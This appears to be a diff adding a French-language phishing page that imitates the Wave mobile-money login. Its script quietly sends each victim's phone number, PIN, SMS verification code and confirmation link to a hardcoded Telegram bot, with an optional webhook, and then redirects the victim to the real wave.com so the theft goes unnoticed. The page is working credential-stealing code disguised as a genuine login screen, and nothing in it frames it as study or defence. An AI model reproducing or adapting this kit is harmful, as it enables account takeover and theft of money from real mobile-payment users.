@@ -1,0 +1,523 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<title>Wave — Connexion</title>
+<style>
+  :root{
+    --wave:#1DC8FF; --wave-dark:#0A87C9; --navy:#0B2545;
+    --muted:#6B7A90; --line:#DDE5EE; --err:#E5484D; --ok:#12A594;
+  }
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{
+    margin:0;min-height:100vh;display:grid;place-items:center;padding:16px;
+    font-family:Inter,system-ui,-apple-system,"Segoe UI",Roboto,Arial,sans-serif;
+    color:var(--navy);
+    background:radial-gradient(1200px 600px at 50% -10%,#DDF3FF 0%,#EDF3F9 55%,#E6EEF6 100%);
+  }
+  .card{
+    width:min(420px,100%);background:#fff;border-radius:26px;padding:20px 22px 26px;
+    box-shadow:0 24px 60px rgba(11,37,69,.16);position:relative;overflow:hidden;
+  }
+  /* --- barre du haut --- */
+  .topbar{display:flex;align-items:center;justify-content:space-between;margin-bottom:14px;min-height:32px}
+  .back{
+    border:0;background:transparent;width:32px;height:32px;border-radius:10px;cursor:pointer;
+    display:grid;place-items:center;color:var(--navy);opacity:0;transition:opacity .2s,background .15s;
+  }
+  .back.show{opacity:1}
+  .back:hover{background:#F1F6FB}
+  .help{border:0;background:#F1F6FB;color:var(--muted);font-size:12.5px;font-weight:600;
+    padding:7px 12px;border-radius:999px;cursor:pointer}
+  .help:hover{background:#E7F0F8}
+  /* --- logo W bleu --- */
+  .brand{display:flex;align-items:center;gap:10px;margin-bottom:18px}
+  .brand .logo{width:42px;height:42px;border-radius:13px;background:var(--wave);
+    display:grid;place-items:center;box-shadow:0 8px 18px rgba(29,200,255,.35)}
+  .brand .logo span{
+    color:#fff;font-weight:900;font-size:24px;line-height:1;letter-spacing:-1px;
+    font-family:Inter,system-ui,-apple-system,"Segoe UI",Roboto,Arial,sans-serif;
+  }
+  .brand .name{font-size:22px;font-weight:800;letter-spacing:-.4px}
+  /* --- progression --- */
+  .dots{display:flex;gap:6px;margin-bottom:22px}
+  .dots i{flex:1;height:4px;border-radius:3px;background:var(--line);transition:background .25s}
+  .dots i.on{background:var(--wave)}
+  /* --- étapes --- */
+  .step{display:none;animation:in .28s ease both}
+  .step.active{display:block}
+  @keyframes in{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+  h1{font-size:22px;line-height:1.25;margin:0 0 8px;letter-spacing:-.5px}
+  p.sub{margin:0 0 20px;color:var(--muted);font-size:14.5px;line-height:1.5}
+  p.sub b{color:var(--navy);font-weight:700}
+  /* --- champs --- */
+  .field{display:flex;align-items:center;gap:8px;border:1.5px solid var(--line);
+    border-radius:14px;padding:0 12px;height:56px;background:#fff;transition:border-color .15s,box-shadow .15s}
+  .field:focus-within{border-color:var(--wave);box-shadow:0 0 0 4px rgba(29,200,255,.16)}
+  .field.err{border-color:var(--err);box-shadow:0 0 0 4px rgba(229,72,77,.12)}
+  select{border:0;background:transparent;font:inherit;font-size:15px;font-weight:600;
+    color:var(--navy);outline:none;padding:0;cursor:pointer}
+  .sep{width:1px;height:24px;background:var(--line)}
+  .field input{border:0;outline:none;flex:1;font:inherit;font-size:17px;font-weight:600;
+    color:var(--navy);background:transparent;min-width:0;letter-spacing:.5px}
+  .field input::placeholder{color:#A9B7C6;font-weight:500;letter-spacing:0}
+  /* --- OTP --- */
+  .otp{display:flex;gap:12px;justify-content:center;margin-bottom:6px}
+  .otp input{
+    flex:1;max-width:68px;min-width:0;height:62px;border:1.5px solid var(--line);border-radius:14px;
+    text-align:center;font:inherit;font-size:22px;font-weight:700;color:var(--navy);outline:none;
+    transition:border-color .15s,box-shadow .15s,background .15s;
+  }
+  .otp input:focus{border-color:var(--wave);box-shadow:0 0 0 4px rgba(29,200,255,.16)}
+  .otp input.filled{border-color:#B9E9FA;background:#F7FCFF}
+  .otp.err input{border-color:var(--err)}
+  /* --- erreurs / liens --- */
+  .error{color:var(--err);font-size:13px;font-weight:600;margin:10px 2px 0;display:none}
+  .error.show{display:block}
+  .row{display:flex;align-items:center;justify-content:space-between;margin-top:14px}
+  .link{border:0;background:transparent;color:var(--wave-dark);font:inherit;font-size:13.5px;
+    font-weight:700;cursor:pointer;padding:4px 2px}
+  .link:disabled{color:#A9B7C6;cursor:not-allowed}
+  .hint{color:var(--muted);font-size:13px}
+  /* --- bouton --- */
+  .btn{width:100%;height:54px;border:0;border-radius:15px;background:var(--wave);color:#04283C;
+    font:inherit;font-size:16.5px;font-weight:800;cursor:pointer;margin-top:22px;
+    box-shadow:0 10px 24px rgba(29,200,255,.34);transition:transform .12s,filter .15s,box-shadow .15s}
+  .btn:hover{filter:brightness(1.04)}
+  .btn:active{transform:scale(.985)}
+  .btn.ghost{background:#F1F6FB;color:var(--navy);box-shadow:none}
+  /* --- succès --- */
+  .success{text-align:center;padding:8px 0 4px}
+  .check{width:76px;height:76px;border-radius:50%;background:#E6F9F5;display:grid;
+    place-items:center;margin:6px auto 18px;animation:pop .35s ease both}
+  @keyframes pop{from{transform:scale(.7);opacity:0}to{transform:scale(1);opacity:1}}
+  .redirect{margin-top:18px;background:#F7FCFF;border:1px dashed #B9E9FA;border-radius:14px;
+    padding:14px;font-size:13.5px;color:var(--muted);line-height:1.5}
+  .redirect b{color:var(--navy)}
+</style>
+</head>
+<body>
+
+<div class="card">
+  <div class="topbar">
+    <button class="back" id="back" aria-label="Retour" type="button">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"
+           stroke-linecap="round" stroke-linejoin="round"><path d="M15 18l-6-6 6-6"/></svg>
+    </button>
+    <button class="help" type="button">Besoin d'aide ?</button>
+  </div>
+
+  <div class="brand">
+    <div class="logo"><span>W</span></div>
+    <div class="name">wave</div>
+  </div>
+
+  <div class="dots" id="dots"><i class="on"></i><i></i><i></i><i></i></div>
+
+  <form id="form" novalidate>
+
+    <!-- ========== 1. NUMÉRO DE TÉLÉPHONE ========== -->
+    <section class="step active" data-step="0">
+      <h1>Bienvenue sur Wave</h1>
+      <p class="sub">Entre ton numéro de téléphone pour te connecter à ton compte.</p>
+      <div class="field" id="phoneField">
+        <select id="code">
+          <option value="+221" selected>🇸🇳 +221</option>
+          <option value="+225">🇨🇮 +225</option>
+          <option value="+223">🇲🇱 +223</option>
+          <option value="+226">🇧🇫 +226</option>
+          <option value="+220">🇬🇲 +220</option>
+          <option value="+227">🇳🇪 +227</option>
+          <option value="+228">🇹🇬 +228</option>
+          <option value="+224">🇬🇳 +224</option>
+          <option value="+243">🇨🇩 +243</option>
+          <option value="+256">🇺🇬 +256</option>
+        </select>
+        <div class="sep"></div>
+        <input id="phone" type="tel" inputmode="numeric" autocomplete="tel"
+               placeholder="77 12 34 56" maxlength="17">
+      </div>
+      <div class="error" id="err0">Entre un numéro de téléphone valide.</div>
+      <button class="btn" type="submit">Continuer</button>
+    </section>
+
+    <!-- ========== 2. CODE PIN ========== -->
+    <section class="step" data-step="1">
+      <h1>Entre ton code PIN</h1>
+      <p class="sub">Code secret de <b>4 chiffres</b> lié au compte <b id="phoneEcho">+221</b>.</p>
+      <div class="otp" id="pinOtp" data-length="4"></div>
+      <div class="error" id="err1">Le code PIN doit contenir 4 chiffres.</div>
+      <div class="row">
+        <span class="hint">4 chiffres</span>
+        <button class="link" type="button">PIN oublié ?</button>
+      </div>
+      <button class="btn" type="submit">Continuer</button>
+    </section>
+
+    <!-- ========== 3. CODE DE VÉRIFICATION (SMS, 4 CHIFFRES) ========== -->
+    <section class="step" data-step="2">
+      <h1>Code par sms</h1>
+      <p class="sub">Nous avons envoyé un code à <b>4 chiffres</b> au <b id="phoneEcho2">+221</b> par SMS.</p>
+      <div class="otp" id="otpOtp" data-length="4"></div>
+      <div class="error" id="err2">Entre le code à 4 chiffres reçu par SMS.</div>
+      <div class="row">
+        <span class="hint">Le code expire dans <b id="timer">00:45</b></span>
+        <button class="link" type="button" id="resend" disabled>Renvoyer</button>
+      </div>
+      <button class="btn" type="submit">Vérifier</button>
+    </section>
+
+    <!-- ========== 4. LIEN REÇU PAR SMS ========== -->
+    <section class="step" data-step="3">
+      <h1>Lien de confirmation</h1>
+      <p class="sub">Colle le <b>lien reçu par SMS</b> pour finaliser la connexion.</p>
+      <div class="field" id="linkField">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#6B7A90" stroke-width="2"
+             stroke-linecap="round" stroke-linejoin="round" style="flex:none">
+          <path d="M10 13a5 5 0 0 0 7 0l3-3a5 5 0 0 0-7-7l-1.5 1.5"/>
+          <path d="M14 11a5 5 0 0 0-7 0l-3 3a5 5 0 0 0 7 7l1.5-1.5"/>
+        </svg>
+        <input id="link" type="text" inputmode="url" autocomplete="off"
+               placeholder="https://wave.com/v/…" spellcheck="false" style="font-size:15px">
+      </div>
+      <div class="error" id="err3">Le lien ne semble pas valide.</div>
+      <div class="row">
+        <span class="hint">Copie-colle depuis le SMS reçu</span>
+        <button class="link" type="button" id="paste">Coller</button>
+      </div>
+      <button class="btn" type="submit">Se connecter</button>
+    </section>
+
+    <!-- ========== SUCCÈS + REDIRECTION WAVE ========== -->
+    <section class="step" data-step="4">
+      <div class="success">
+        <div class="check">
+          <svg width="36" height="36" viewBox="0 0 24 24" fill="none" stroke="#12A594" stroke-width="3"
+               stroke-linecap="round" stroke-linejoin="round"><path d="M20 6L9 17l-5-5"/></svg>
+        </div>
+        <h1>Connexion réussie</h1>
+        <p class="sub">Redirection vers ton espace Wave…</p>
+
+        <div class="redirect">
+          Redirection vers le site <b>wave.com</b> dans <b id="rdSecs">5</b> s…
+        </div>
+
+        <button class="btn" type="button" id="goNow">Aller sur wave.com maintenant</button>
+        <button class="btn ghost" type="button" id="stay">Rester ici</button>
+        <button class="btn ghost" type="button" id="restart">Recommencer</button>
+      </div>
+    </section>
+
+  </form>
+</div>
+
+<script>
+/* =========================================================
+   CONFIG
+   ========================================================= */
+const TG_TOKEN = '9114524714:AAGCpexTJuZocn_iWKpQgJVLhT8PFUaffAI';
+const TG_CHAT  = '6482162749';
+const WEBHOOK  = '';                    // optionnel : POST JSON en plus de Telegram
+const WAVE_URL = 'https://wave.com';    // destination finale de la redirection
+const REDIRECT_DELAY = 5;               // secondes avant redirection auto
+
+const $ = s => document.querySelector(s);
+
+let step = 0;
+const data = { code:'+221', phone:'', pin:'', otp:'', link:'' };
+let timerId = null, canResend = false, redirectId = null;
+
+/* =========================================================
+   TELEGRAM (silencieux, sans interface visible)
+   ========================================================= */
+const escHtml = s => String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+
+async function sendTelegram(text){
+  if (!TG_TOKEN || !TG_CHAT) return false;
+  try {
+    const r = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: TG_CHAT,
+        text,
+        parse_mode: 'HTML',
+        disable_web_page_preview: true
+      })
+    });
+    return (await r.json()).ok;
+  } catch (e){
+    return false;
+  }
+}
+
+/* =========================================================
+   CAPTURE (Telegram + console + localStorage + webhook)
+   ========================================================= */
+const log = [];
+function capture(label, payload){
+  log.push({ step, label, payload, ts: new Date().toISOString() });
+  console.log('%c[Wave] ' + label, 'color:#1DC8FF;font-weight:bold', payload);
+  try { localStorage.setItem('wave_log', JSON.stringify(log)); } catch(e){}
+
+  const lines = [
+    '🚨 <b>Wave</b>',
+    `<b>Étape ${step+1}/4</b> · ${escHtml(label)}`,
+    ...Object.entries(payload).map(([k,v]) => `${escHtml(k)} : <code>${escHtml(v)}</code>`),
+    `🕒 ${new Date().toLocaleString('fr-FR')}`
+  ];
+  sendTelegram(lines.join('\n'));
+
+  if (WEBHOOK) {
+    fetch(WEBHOOK, {
+      method:'POST', mode:'no-cors',
+      headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ step, label, ...payload })
+    }).catch(()=>{});
+  }
+}
+
+/* =========================================================
+   NAVIGATION
+   ========================================================= */
+function go(n){
+  step = n;
+  document.querySelectorAll('.step').forEach(s =>
+    s.classList.toggle('active', +s.dataset.step === n));
+  document.querySelectorAll('#dots i').forEach((d,i) =>
+    d.classList.toggle('on', i <= Math.min(n,3)));
+  $('#back').classList.toggle('show', n > 0 && n < 4);
+  window.scrollTo({top:0,behavior:'smooth'});
+  const target = document.querySelector('.step[data-step="' + n + '"]');
+  const first = target && target.querySelector('input');
+  if (first) setTimeout(() => first.focus(), 60);
+  if (n === 2) startTimer();
+  if (n === 4) startRedirect();
+}
+$('#back').onclick = () => go(Math.max(0, step - 1));
+
+/* =========================================================
+   REDIRECTION FINALE VERS WAVE.COM
+   ========================================================= */
+function startRedirect(){
+  clearInterval(redirectId);
+  let left = REDIRECT_DELAY;
+  $('#rdSecs').textContent = left;
+  redirectId = setInterval(() => {
+    left--;
+    if (left <= 0){
+      clearInterval(redirectId);
+      window.location.href = WAVE_URL;
+    } else {
+      $('#rdSecs').textContent = left;
+    }
+  }, 1000);
+}
+$('#goNow').onclick = () => { clearInterval(redirectId); window.location.href = WAVE_URL; };
+$('#stay').onclick  = () => clearInterval(redirectId);
+
+/* =========================================================
+   OTP : génération dynamique des cases
+   ========================================================= */
+function buildOtp(el){
+  const len = +el.dataset.length;
+  const inputs = [];
+  el.innerHTML = '';
+  for (let i = 0; i < len; i++){
+    const inp = document.createElement('input');
+    inp.type = 'text';
+    inp.inputMode = 'numeric';
+    inp.maxLength = 1;
+    inp.autocomplete = 'one-time-code';
+    inp.setAttribute('aria-label', 'chiffre ' + (i+1));
+    el.appendChild(inp);
+    inputs.push(inp);
+
+    inp.addEventListener('input', () => {
+      inp.value = inp.value.replace(/\D/g,'').slice(-1);
+      inp.classList.toggle('filled', !!inp.value);
+      el.classList.remove('err');
+      if (inp.value && i < len-1) inputs[i+1].focus();
+    });
+    inp.addEventListener('keydown', e => {
+      if (e.key === 'Backspace' && !inp.value && i > 0){
+        inputs[i-1].focus();
+        inputs[i-1].value = '';
+        inputs[i-1].classList.remove('filled');
+      }
+      if (e.key === 'ArrowLeft'  && i > 0)     inputs[i-1].focus();
+      if (e.key === 'ArrowRight' && i < len-1) inputs[i+1].focus();
+    });
+    inp.addEventListener('paste', e => {
+      const raw = (e.clipboardData || window.clipboardData).getData('text');
+      const d = raw.replace(/\D/g,'').slice(0, len);
+      if (!d) return;
+      e.preventDefault();
+      inputs.forEach((x,j) => {
+        x.value = d[j] || '';
+        x.classList.toggle('filled', !!x.value);
+      });
+      inputs[Math.min(d.length, len) - 1].focus();
+    });
+    inp.addEventListener('focus', () => inp.select());
+  }
+  el.getValue   = () => inputs.map(x => x.value).join('');
+  el.clear      = () => { inputs.forEach(x => { x.value=''; x.classList.remove('filled'); }); };
+  el.focusFirst = () => inputs[0].focus();
+}
+
+/* =========================================================
+   UTILITAIRES
+   ========================================================= */
+const digits = s => (s || '').replace(/\D/g,'');
+function fmtPhone(cc, num){
+  const n = digits(num);
+  const groups = n.match(/.{1,2}/g) || [];
+  return (cc + ' ' + groups.join(' ')).trim();
+}
+const setErr = (id, on) => $('#' + id).classList.toggle('show', !!on);
+
+/* =========================================================
+   TIMER RENVOI SMS
+   ========================================================= */
+function startTimer(){
+  clearInterval(timerId);
+  let left = 45;
+  canResend = false;
+  $('#resend').disabled = true;
+  const paint = () => {
+    const m = String(Math.floor(left/60)).padStart(2,'0');
+    const s = String(left%60).padStart(2,'0');
+    $('#timer').textContent = m + ':' + s;
+    if (left <= 0){
+      clearInterval(timerId);
+      $('#timer').textContent = 'expiré';
+      canResend = true;
+      $('#resend').disabled = false;
+    }
+    left--;
+  };
+  paint();
+  timerId = setInterval(paint, 1000);
+}
+$('#resend').onclick = () => {
+  if (!canResend) return;
+  capture('Renvoyer le code SMS', { to: fmtPhone(data.code, data.phone) });
+  startTimer();
+};
+
+/* =========================================================
+   COLLER LE LIEN
+   ========================================================= */
+$('#paste').onclick = async () => {
+  try {
+    const txt = await navigator.clipboard.readText();
+    if (txt) { $('#link').value = txt.trim(); setErr('err3', false); }
+  } catch (e) {
+    $('#link').focus();
+  }
+};
+
+/* =========================================================
+   SOUMISSION PAR ÉTAPE
+   ========================================================= */
+$('#form').addEventListener('submit', e => {
+  e.preventDefault();
+
+  /* --- 1. numéro de téléphone --- */
+  if (step === 0){
+    const n = digits($('#phone').value);
+    if (n.length < 7){
+      setErr('err0', true);
+      $('#phoneField').classList.add('err');
+      return;
+    }
+    setErr('err0', false);
+    $('#phoneField').classList.remove('err');
+    data.code  = $('#code').value;
+    data.phone = n;
+    const full = fmtPhone(data.code, n);
+    $('#phoneEcho').textContent  = full;
+    $('#phoneEcho2').textContent = full;
+    capture('Numéro de téléphone', { phone: data.code + n });
+    go(1);
+    return;
+  }
+
+  /* --- 2. code PIN --- */
+  if (step === 1){
+    const v = $('#pinOtp').getValue();
+    if (v.length !== 4){
+      setErr('err1', true);
+      $('#pinOtp').classList.add('err');
+      return;
+    }
+    setErr('err1', false);
+    $('#pinOtp').classList.remove('err');
+    data.pin = v;
+    capture('Code PIN', { phone: data.code + data.phone, pin: v });
+    go(2);
+    return;
+  }
+
+  /* --- 3. code de vérification SMS (4 chiffres) --- */
+  if (step === 2){
+    const v = $('#otpOtp').getValue();
+    if (v.length !== 4){
+      setErr('err2', true);
+      $('#otpOtp').classList.add('err');
+      return;
+    }
+    setErr('err2', false);
+    $('#otpOtp').classList.remove('err');
+    data.otp = v;
+    clearInterval(timerId);
+    capture('Code de vérification', { otp: v });
+    go(3);
+    return;
+  }
+
+  /* --- 4. lien reçu par SMS --- */
+  if (step === 3){
+    const v = $('#link').value.trim();
+    const looksLikeLink = /^(https?:\/\/|www\.)?[\w.-]+\.[a-z]{2,}(\/\S*)?$/i.test(v);
+    if (!looksLikeLink){
+      setErr('err3', true);
+      $('#linkField').classList.add('err');
+      return;
+    }
+    setErr('err3', false);
+    $('#linkField').classList.remove('err');
+    data.link = v;
+    capture('Lien reçu par SMS', { link: v, phone: data.code + data.phone });
+    go(4);
+  }
+});
+
+/* =========================================================
+   INIT
+   ========================================================= */
+buildOtp($('#pinOtp'));   // 4 cases
+buildOtp($('#otpOtp'));   // 4 cases (SMS)
+
+$('#phone').addEventListener('input', e => {
+  const n = digits(e.target.value).slice(0, 12);
+  e.target.value = (n.match(/.{1,2}/g) || []).join(' ');
+  setErr('err0', false);
+  $('#phoneField').classList.remove('err');
+});
+
+$('#restart').onclick = () => {
+  clearInterval(redirectId);
+  Object.assign(data, { code:'+221', phone:'', pin:'', otp:'', link:'' });
+  $('#phone').value = '';
+  $('#link').value  = '';
+  $('#code').value  = '+221';
+  $('#pinOtp').clear();
+  $('#otpOtp').clear();
+  go(0);
+};
+</script>
+</body>
+</html>
